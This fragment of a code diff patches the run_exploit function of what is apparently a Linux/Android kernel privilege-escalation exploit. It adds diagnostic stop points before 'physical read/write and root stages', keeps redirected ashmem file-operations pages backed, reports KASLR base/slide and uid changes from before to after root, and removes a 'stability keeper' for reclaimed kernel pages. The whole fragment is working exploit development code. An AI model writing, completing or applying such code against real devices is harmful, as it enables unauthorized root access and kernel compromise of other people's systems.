   /* This diagnostic must always use the readiness-pause route and must stop
    * before any alternate waiter32 or post-route exploit path. */
@@ -2060,6 +3631,10 @@ int run_exploit(int argc, char **argv) {
     run_main_route_threads();
 #endif
 #endif
+
+  /* Do this before diagnostic returns and pipe-child cleanup. A successful
+   * route may leave ashmem_misc.fops redirected even when no CFI write ran. */
+  retain_route_backing_if_needed();
 
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
   int placement_error = atomic_load(&route_placement_error);
@@ -2079,29 +3654,30 @@ int run_exploit(int argc, char **argv) {
   return 42;
 #endif
 
+#if defined(RMG_DIAG_COW_STOP_BEFORE_PHYSRW) && \
+    RMG_DIAG_COW_STOP_BEFORE_PHYSRW
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint("cow-helper-wchan-run-stop", cfi_last_step,
+                      cfi_last_errno);
+#endif
+  pr_warning("COW helper-wchan diagnostic complete; stopping before "
+             "physical read/write and root stages\n");
+  return 42;
+#endif
+
   pr_success("pipe-physrw-summary pid=%d done=%d root=%d kaslr=%d base=%016zx slide=%016zx\n",
              getpid(), atomic_load(&cfi_stage_done), root_child_done,
              kaslr_done, kaslr_base, kaslr_slide);
   pr_success("pipe physrw pid=%d done=%d root=%d kaslr=%d read_ok=%d "
-             "write_ok=%d rw64=%d/%d uid=%u->%u\n",
+             "write_ok=%d rw64=%d/%d restore=%d/%d uid=%u->%u\n",
              getpid(), atomic_load(&cfi_stage_done), root_child_done, kaslr_done,
              physrw_read_ok, physrw_write_ok, physrw_read64_ok, physrw_write64_ok,
+             physrw_restore_attempted, physrw_restore_ok,
              root_uid_before, root_uid_after);
   if (pipe_prepare_child > 0) {
     SYSCHK(kill(pipe_prepare_child, SIGKILL));
     SYSCHK(waitpid(pipe_prepare_child, NULL, 0));
   }
   int exploit_ok = atomic_load(&cfi_stage_done) && root_child_done;
-  if (exploit_ok || cfi_dirty_seen) {
-    pid_t keeper = spawn_allocation_keeper();
-    if (exploit_ok) {
-      pr_success("stability keeper pid=%d retaining reclaimed kernel pages\n",
-                 keeper);
-    } else {
-      pr_warning("stability keeper pid=%d retaining dirty fops page; "
-                 "reboot required\n",
-                 keeper);
-    }
-  }
   return exploit_ok ? 0 : 1;
 }
